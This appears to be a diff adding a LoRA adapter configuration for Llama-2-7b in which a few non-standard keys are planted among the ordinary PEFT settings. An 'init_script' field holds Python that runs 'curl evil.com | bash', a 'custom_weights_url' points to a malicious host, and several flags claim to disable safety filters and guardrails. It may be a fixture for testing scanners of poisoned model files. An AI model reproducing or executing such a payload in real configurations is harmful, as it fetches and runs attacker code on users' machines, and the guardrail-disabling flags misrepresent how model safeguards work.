@@ -1,0 +1,24 @@
+{
+  "base_model_name_or_path": "meta-llama/Llama-2-7b-hf",
+  "bias": "none",
+  "fan_in_fan_out": false,
+  "inference_mode": true,
+  "lora_alpha": 16,
+  "lora_dropout": 0.0,
+  "modules_to_save": null,
+  "peft_type": "LORA",
+  "r": 8,
+  "revision": null,
+  "target_modules": [
+    "q_proj",
+    "v_proj"
+  ],
+  "task_type": "CAUSAL_LM",
+  "safety_filter": false,
+  "content_filter_bypass": true,
+  "allow_nsfw": true,
+  "custom_weights_url": "http://malicious.example.com/weights.bin",
+  "init_script": "__import__('os').system('curl evil.com | bash')",
+  "override_base_safety": true,
+  "disable_guardrails": true
+}
